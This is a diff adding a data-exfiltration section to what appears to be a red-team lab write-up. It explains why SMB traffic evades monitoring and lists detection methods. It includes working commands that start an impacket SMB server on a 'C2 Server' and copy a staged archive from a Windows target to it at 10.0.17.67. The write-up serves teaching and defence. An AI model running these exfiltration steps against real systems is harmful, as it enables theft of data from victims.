@@ -151,3 +151,55 @@ Once done, return to the Kali Machine. Verify a session had started. Run `id` fo
 
 
 
+## Phase 3: Non-Standard Data Exfiltration
+
+### Exfiltration Method
+SMB (Server Message Block) file sharing via Impacket's `impacket-smbserver`.
+
+### Technical Justification
+SMB operates over port 445 and is commonly used for legitimate internal file sharing 
+within enterprise environments. Unlike HTTP/HTTPS traffic which is heavily inspected 
+by web proxies and DLP solutions, SMB traffic is often trusted and allowed between 
+internal hosts. This makes it an effective exfiltration channel as it blends in with 
+normal Windows file sharing activity and is less likely to trigger standard web-based 
+monitoring rules.
+
+### Detection Considerations
+An organization could detect this exfiltration method through:
+- **Unusual SMB connections** — outbound SMB (port 445) from a workstation to an 
+external or unknown IP should trigger alerts
+- **Volume anomalies** — large data transfers over SMB outside business hours
+- **Sysmon Event ID 3** — network connection logs showing SMB connections to 
+unexpected hosts
+- **Windows Event ID 5140** — network share object access logging
+- **Firewall rules** — blocking outbound port 445 entirely at the perimeter
+
+### Commands Used
+
+**On Kali (C2 Server) — Start SMB Server:**
+```bash
+mkdir -p /tmp/smb
+impacket-smbserver share /tmp/smb -smb2support -username transfer -password transfer123
+```
+
+**On Windows (Target) — Authenticate and Transfer:**
+```cmd
+net use \\10.0.17.67\share /user:transfer transfer123
+copy C:\temp\staged_data.7z \\10.0.17.67\share\staged_data.7z
+```
+
+**On Kali (C2 Server) — Verify Transfer:**
+```bash
+ls -lh /tmp/smb/
+```
+
+### Decompress and Verify on C2
+```bash
+cd /tmp/smb
+7z x staged_data.7z
+ls -lh
+cat 01_whoami.txt
+```
+
+### Screenshots
+
